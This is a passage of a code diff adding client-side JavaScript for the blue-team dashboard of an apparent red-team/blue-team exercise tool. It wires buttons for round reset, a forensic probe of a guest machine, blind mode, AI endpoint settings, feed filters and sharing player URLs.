+  };
+  $("btn-reset").onclick = async () => {
+    $("btn-reset").disabled = true;
+    $("btn-reset").textContent = "Resetting…";
+    try {
+      const r = await fetch("/api/blue/reset", { method: "POST", headers: blueHeaders(), body: "{}" });
+      if (r.status === 403) $("token-warn").style.display = "block";
+    } finally {
+      $("btn-reset").disabled = false;
+      $("btn-reset").textContent = "Reset Round";
+    }
+  };
+  $("btn-inspect").onclick = async () => {
+    const d = $("forensic-drawer");
+    d.classList.add("open");
+    d.textContent = "Running forensic probe inside guest…";
+    const r = await fetch("/api/blue/inspect", { method: "POST", headers: blueHeaders(), body: "{}" });
+    if (r.status === 403) { $("token-warn").style.display = "block"; d.classList.remove("open"); return; }
+    const res = await r.json();
+    d.textContent = res.error ? ("Probe error: " + res.error) : ("=== Guest Forensic Snapshot ===\n" + (res.stdout || "") + (res.stderr ? "\n[stderr]\n" + res.stderr : ""));
+  };
+  $("btn-blind").onclick = () => {
+    blindMode = !blindMode;
+    $("btn-blind").textContent = "Blind Mode: " + (blindMode ? "ON" : "OFF");
+    $("btn-blind").classList.toggle("btn-blue", blindMode);
+    rerenderFeed();
+  };
+  $("btn-ai-toggle").onclick = () => $("ai-box").classList.toggle("open");
+  $("btn-ai-save").onclick = async () => {
+    const r = await fetch("/api/blue/config", {
+      method: "POST",
+      headers: blueHeaders(),
+      body: JSON.stringify({
+        enabled: $("ai-enabled").checked,
+        endpoint: $("ai-endpoint").value.trim(),
+        model: $("ai-model").value.trim(),
+        api_key: $("ai-key").value.trim(),
+      }),
+    });
+    if (r.status === 403) { $("token-warn").style.display = "block"; return; }
+    if (r.ok) {
+      $("btn-ai-toggle").classList.toggle("btn-blue", $("ai-enabled").checked);
+      $("ai-box").classList.remove("open");
+    }
+  };
+  $("btn-save-token").onclick = () => {
+    blueToken = $("manual-token").value.trim();
+    $("token-warn").style.display = "none";
+    refreshState();
+  };
+  $("btn-clear-log").onclick = () => { allEvents = []; rerenderFeed(); };
+  document.querySelectorAll(".fbtn").forEach((b) => {
+    b.onclick = () => {
+      activeFilter = b.dataset.filter;
+      document.querySelectorAll(".fbtn").forEach((x) => x.classList.toggle("on", x === b));
+      rerenderFeed();
+    };
+  });
+
+  $("btn-copy-links").onclick = async () => {
+    const origin = window.location.origin;
+    const txt = "Red Team: " + origin + "/red\nBlue Team: " + origin + "/blue" + (blueToken ? "?token=" + blueToken : "");
+    try {
+      await navigator.clipboard.writeText(txt);
+      $("btn-copy-links").textContent = "Copied!";
+      setTimeout(() => ($("btn-copy-links").textContent = "Share 2P URLs"), 1500);
+    } catch {
+      prompt("2-Player URLs:", txt);
+    }
+  };
+
+  refreshState();
+  connectSse();
+})();
+</script>
+</body>
+</html>
